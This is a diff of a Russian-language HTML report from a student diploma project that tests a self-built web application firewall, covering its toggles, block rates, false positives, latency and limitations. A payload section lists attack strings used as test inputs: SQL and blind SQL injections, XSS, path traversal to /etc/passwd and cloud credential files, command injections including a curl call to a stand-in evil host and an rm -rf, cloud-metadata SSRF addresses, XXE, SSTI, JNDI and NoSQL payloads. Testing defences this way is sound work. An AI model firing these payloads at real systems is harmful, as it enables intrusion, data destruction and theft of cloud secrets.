@@ -19,13 +19,13 @@
 <main>
   <p class="eyebrow">WAF IN CLOUD-BASED ENVIRONMENTS · ДИПЛОМНЫЙ ПРОЕКТ</p>
   <h1>Проверка всех видов защиты</h1>
-  <p class="lead">Каждый тумблер со страницы <a href="https://kali.pythonanywhere.com/settings/">настроек WAF</a> проверен атаками и обычными запросами в трёх состояниях: <b>ON (Block)</b>, <b>OFF</b> и <b>ON в режиме Monitor</b>. Отдельно атаки отправлены на боевой WAF в облаке PythonAnywhere.</p>
+  <p class="lead">Каждый из 19 тумблеров со страницы <a href="https://kali.pythonanywhere.com/settings/">настроек WAF</a> проверен атаками и обычными запросами в трёх состояниях: <b>ON (Block)</b>, <b>OFF</b> и <b>ON в режиме Monitor</b>. Отдельно атаки отправлены на боевой WAF в облаке PythonAnywhere.</p>
 
   <section class="cards">
-    <div class="card"><span>Защит проверено</span><strong>11 / 11</strong><small>все работают как заявлено</small></div>
-    <div class="card"><span>Атак заблокировано (ON)</span><strong>68 / 68</strong><small>SQLi, XSS, Traversal, CMD, заголовки</small></div>
-    <div class="card"><span>Ложные срабатывания</span><strong>0 / 35</strong><small>обычные запросы не заблокированы</small></div>
-    <div class="card"><span>Боевой WAF (облако)</span><strong>10 / 10</strong><small>атак отбито на kali.pythonanywhere.com</small></div>
+    <div class="card"><span>Защит проверено</span><strong>19 / 19</strong><small>11 базовых + 8 облачных</small></div>
+    <div class="card"><span>Атак заблокировано (ON)</span><strong>169 / 169</strong><small>68 базовых + 101 облачная</small></div>
+    <div class="card"><span>Ложные срабатывания</span><strong>0 / 91</strong><small>обычные запросы не заблокированы</small></div>
+    <div class="card"><span>Боевой WAF (облако)</span><strong>19 / 19</strong><small>атак отбито на kali.pythonanywhere.com</small></div>
   </section>
 
   <section>
@@ -51,9 +51,9 @@
       <thead><tr><th>#</th><th>Защита</th><th>ON (Block)</th><th>OFF</th><th>Monitor</th><th>Облако</th><th>Итог</th></tr></thead>
       <tbody>
         <tr><td>00</td><td><b>Master WAF</b><small>Block / Monitor / Disabled</small></td><td>XSS → 403</td><td>Disabled → 200</td><td>200 + событие XSS-001</td><td>Block</td><td class="ok">Работает</td></tr>
-        <tr><td>01</td><td><b>SQL Injection</b><small>SQLI-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>01</td><td><b>SQL Injection</b><small>SQLI-001</small></td><td>16/16 → 403</td><td>12/16 прошли, 4 поймал Blind SQLi***</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
         <tr><td>02</td><td><b>XSS</b><small>XSS-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
-        <tr><td>03</td><td><b>Path Traversal</b><small>TRAV-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>03</td><td><b>Path Traversal</b><small>TRAV-001</small></td><td>16/16 → 403</td><td>14/16 прошли, 2 поймал Cloud Credentials***</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
         <tr><td>04</td><td><b>Command Injection</b><small>CMD-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
         <tr><td>05</td><td><b>Suspicious Headers</b><small>HEADER-001</small></td><td>4/4 заблокированы</td><td>3 из 4 прошли*</td><td>3/3 записаны</td><td>1/1 → 403</td><td class="ok">Работает</td></tr>
         <tr><td>06</td><td><b>Rate Limiting</b><small>RATE-001</small></td><td>429 с 91-го запроса к маршруту и со 121-го в сумме</td><td>100/100 прошли</td><td>100 прошли, 10 событий</td><td>не тестировали</td><td class="ok">Работает</td></tr>
@@ -66,7 +66,29 @@
     </table>
     </div>
     <p class="note">* Заголовок с управляющим символом блокируется всегда, даже при выключенном тумблере: его отбрасывает обязательная проверка HTTP-протокола (HTTP-001, код 400) ещё до детекторов.<br>
-    ** Когда тумблер выключен, WAF пропускает большое тело, но Flask всё равно отвечает 413 из-за своего лимита <code>MAX_CONTENT_LENGTH</code> в 1 МБ. Это второй рубеж защиты.</p>
+    ** Когда тумблер выключен, WAF пропускает большое тело, но Flask всё равно отвечает 413 из-за своего лимита <code>MAX_CONTENT_LENGTH</code> в 1 МБ. Это второй рубеж защиты.<br>
+    *** Детекторы частично пересекаются намеренно: <code>SLEEP(5)</code> — это и классическая, и слепая SQL-инъекция, а <code>/proc/self/environ</code> — и обход пути, и попытка достать облачные секреты. Если выключить один тумблер, такую атаку остановит соседний. Каждый детектор при этом выключается независимо: атака, которую ловит только он, при OFF проходит.</p>
+  </section>
+
+  <section>
+    <h2>Облачные защиты</h2>
+    <p>Атаки, характерные именно для приложений в облаке: кража временных ключей через сервис метаданных (так в 2019 году взломали Capital One в AWS), утечка файлов с ключами, Log4Shell и инъекции в облачные NoSQL-базы. Каждая защита — отдельный тумблер на странице настроек.</p>
+    <div class="table-wrap">
+    <table>
+      <thead><tr><th>#</th><th>Защита</th><th>ON (Block)</th><th>OFF</th><th>Monitor</th><th>Облако</th><th>Итог</th></tr></thead>
+      <tbody>
+        <tr><td>12</td><td><b>Blind SQL Injection</b><small>BSQLI-001</small></td><td>16/16 → 403</td><td>4/16 прошли, 12 поймал SQLi***</td><td>16/16 записаны</td><td id="cloud-bsqli">1/1 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>13</td><td><b>SSRF &amp; Cloud Metadata</b><small>SSRF-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td id="cloud-ssrf">2/2 → 403 (в т.ч. десятичный IP)</td><td class="ok">Работает</td></tr>
+        <tr><td>14</td><td><b>Cloud Credential Files</b><small>CLOUD-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td id="cloud-cred">1/1 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>15</td><td><b>XXE</b><small>XXE-001</small></td><td>10/10 → 403</td><td>6/10 прошли, 4 поймали SSRF/Traversal***</td><td>10/10 записаны</td><td id="cloud-xxe">1/1 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>16</td><td><b>Template Injection</b><small>SSTI-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td id="cloud-ssti">1/1 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>17</td><td><b>Log4Shell / JNDI</b><small>JNDI-001</small></td><td>12/12 → 403</td><td>4/12 прошли, 8 поймал SSRF (ldap://, rmi://)***</td><td>12/12 записаны</td><td id="cloud-jndi">1/1 → 403 (в User-Agent)</td><td class="ok">Работает</td></tr>
+        <tr><td>18</td><td><b>NoSQL Injection</b><small>NOSQL-001</small></td><td>14/14 → 403</td><td>14/14 прошли</td><td>14/14 записаны</td><td id="cloud-nosql">1/1 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>19</td><td><b>Credential Leak Prevention</b><small>LEAK-001, проверка ответов</small></td><td>ответ с ключом AWS → 502, ключ не ушёл</td><td>200, ключ виден клиенту</td><td>200 + событие LEAK-001</td><td id="cloud-leak">только на стенде****</td><td class="ok">Работает</td></tr>
+      </tbody>
+    </table>
+    </div>
+    <p class="note">Ложных срабатываний у облачных детекторов: 0 из 56 обычных запросов (ссылки на unsplash и chillibek.online, вес «0.5», «{{name}}», «${price}», «Kubernetes course», обычный XML заказа). Для проверки утечки в тестовую базу добавлялось блюдо, в описании которого случайно оказался ключ AWS. Так выглядит типичная ошибка конфигурации.<br>**** На проде утечку не воспроизводили: для этого пришлось бы записать ключ в боевую базу.</p>
   </section>
 
   <section>
@@ -76,21 +98,27 @@
       <div><h3>XSS</h3><code>&lt;script&gt;alert(1)&lt;/script&gt;</code><code>&lt;img src=x onerror=…&gt;</code><code>&lt;svg onload=…&gt;</code><code>javascript:alert(…)</code><code>%3Cscript%3E…</code><code>&amp;lt;script&amp;gt;</code> (HTML-сущности)<code>&lt;iframe srcdoc=…&gt;</code><code>jav&amp;#x09;ascript:</code></div>
       <div><h3>Path Traversal</h3><code>../../etc/passwd</code><code>..%2f..%2f</code><code>%252e%252e%252f</code><code>..\..\windows\win.ini</code><code>/.env</code><code>/.git/config</code><code>/proc/self/environ</code><code>C:/Windows/System32</code></div>
       <div><h3>Command Injection</h3><code>; whoami</code><code>| whoami</code><code>$(curl http://evil…)</code><code>`id`</code><code>&amp;&amp; ping -c 1 …</code><code>|| uname -a</code><code>; rm -rf /tmp/x</code><code>; python3 -c 1</code></div>
+      <div><h3>Blind SQLi</h3><code>1 AND ASCII(SUBSTRING(version(),1,1))&gt;52</code><code>WAITFOR DELAY '0:0:5'</code><code>AND 1=2--</code><code>IF(1=1,SLEEP(5),0)</code><code>SL/**/EEP(5)</code><code>xp_dirtree '\\attacker…'</code><code>UTL_HTTP.REQUEST(…)</code></div>
+      <div><h3>SSRF / метаданные</h3><code>http://169.254.169.254/latest/meta-data/…</code><code>metadata.google.internal</code><code>http://2852039166/</code><code>http://0xa9fea9fe/</code><code>[::ffff:169.254.169.254]</code><code>169.254.169.254.nip.io</code><code>gopher://127.0.0.1:6379</code><code>100.100.100.200</code></div>
+      <div><h3>Облачные секреты</h3><code>~/.aws/credentials</code><code>/root/.kube/config</code><code>/var/run/secrets/kubernetes.io/…/token</code><code>docker.sock</code><code>application_default_credentials.json</code><code>terraform.tfstate</code><code>${env:AWS_SECRET_ACCESS_KEY}</code></div>
+      <div><h3>XXE · SSTI · JNDI · NoSQL</h3><code>&lt;!ENTITY x SYSTEM "file:///etc/passwd"&gt;</code><code>xi:include</code><code>{{7*7}}</code><code>{{''.__class__.__mro__…}}</code><code>${T(java.lang.Runtime)…}</code><code>${jndi:ldap://…}</code><code>${${::-j}${::-n}${::-d}${::-i}:…}</code><code>{"$ne": null}</code><code>user[$ne]=admin</code><code>$where</code></div>
       <div class="benign"><h3>Мирные запросы (не должны блокироваться)</h3><code>Борщ с говядиной</code><code>O'Brien</code><code>select a table near window</code><code>5 &lt; 6 and 7 &gt; 3</code><code>Tom &amp; Jerry</code><code>menu/soups/../salads</code><code>fish &amp; chips</code><code>cat food; dog food</code><code>ping pong table</code></div>
     </div>
   </section>
 
   <section>
     <h2>Производительность</h2>
-    <p>Медиана времени обычного запроса к меню на стенде: <b id="lat-on">104 мс</b> со всеми защитами против <b id="lat-off">63 мс</b> с выключенным WAF, 95-й перцентиль <b id="lat-p95">125 мс</b> против <b id="lat-p95off">73 мс</b>. Основная часть задержки — не регулярные выражения, а запись счётчиков rate limit в SQLite с <code>synchronous=FULL</code> на каждый запрос. Замеры сделаны на ноутбуке под Windows; в облаке цифры будут другими.</p>
+    <p>Медиана времени обычного запроса к меню на стенде: <b id="lat-on">130 мс</b> со всеми 19 защитами против <b id="lat-off">69 мс</b> с выключенным WAF, 95-й перцентиль <b id="lat-p95">146 мс</b> против <b id="lat-p95off">78 мс</b>. Основная часть задержки — не регулярные выражения, а запись счётчиков rate limit в SQLite с <code>synchronous=FULL</code> на каждый запрос. Замеры сделаны на ноутбуке под Windows; в облаке цифры будут другими.</p>
   </section>
 
   <section>
     <h2>Выводы</h2>
     <ol class="conclusions">
-      <li><b>Все 11 защит работают и честно управляются тумблерами.</b> ON блокирует, OFF пропускает, Monitor пропускает и записывает событие. Изменение применяется со следующего запроса, без перезапуска сервера.</li>
+      <li><b>Все 19 защит работают и честно управляются тумблерами.</b> ON блокирует, OFF пропускает, Monitor пропускает и записывает событие. Изменение применяется со следующего запроса, без перезапуска сервера.</li>
       <li><b>Детекторы инъекций (SQLi, XSS, Traversal, CMD) отбили 64 из 64 атак</b>, включая обфускацию комментариями, URL- и двойное кодирование и HTML-сущности, без единого ложного срабатывания на 32 мирных запросах. Каждый детектор независим: если выключить один, остальные продолжают работать.</li>
-      <li><b>Защита работает в облаке, а не только локально.</b> Боевой WAF на PythonAnywhere заблокировал все 10 атакующих запросов и пропустил обычный запрос к меню. Ответы приходят с заголовками безопасности (HSTS, X-Frame-Options, nosniff, CSP), а CORS разрешён только для chillibek.online.</li>
+      <li><b>Облачные защиты закрывают атаки, специфичные для облака.</b> SSRF к сервису метаданных (включая десятичную, шестнадцатеричную, восьмеричную и IPv6-запись адреса 169.254.169.254 и DNS-сервисы вроде nip.io), чтение файлов с облачными ключами, XXE, SSTI, Log4Shell с вложенной обфускацией и NoSQL-инъекции — все 101 атака заблокированы, ложных срабатываний нет. Слепая SQL-инъекция вынесена в отдельный детектор: она не возвращает данные в ответе, поэтому её узнают по функциям задержки и посимвольным сравнениям.</li>
+      <li><b>WAF проверяет не только запросы, но и ответы.</b> Даже если из-за ошибки в базе или в коде в ответ попал ключ AWS, приватный ключ или файл сервисного аккаунта, Credential Leak Prevention не выпустит его наружу. Это последний рубеж на случай, когда атаку не распознали на входе.</li>
+      <li><b>Защита работает в облаке, а не только локально.</b> Боевой WAF на PythonAnywhere заблокировал все 19 атакующих запросов (10 базовых и 9 облачных) и пропустил обычный запрос к меню. Ответы приходят с заголовками безопасности (HSTS, X-Frame-Options, nosniff, CSP), а CORS разрешён только для chillibek.online.</li>
       <li><b>Защита входа сделана обязательной.</b> На проде выключить её нельзя (API отвечает 422), и даже в режиме Monitor 6-я неверная попытка входа получает 429. Аккаунт блокируется для всех IP, то есть распределённый подбор пароля тоже упирается в лимит.</li>
       <li><b>Защита эшелонирована.</b> Проверка HTTP-протокола, лимит размера во Flask и аудит изменений настроек работают независимо от тумблеров.</li>
       <li><b>Ограничения.</b> Детекторы построены на правилах, это не полноценный движок OWASP CRS, поэтому новые техники обхода нужно покрывать новыми правилами (см. <code>security/reports/bypass-results.txt</code>). Лимиты считаются по IP: пользователи за общим NAT, например в сети университета, делят один счётчик. Статические страницы на GitHub Pages идут мимо WAF; он защищает API ресторана и панель управления. Хранилище политики на SQLite — сознательный компромисс бесплатного тарифа PythonAnywhere: для большой нагрузки нужна серверная БД.</li>
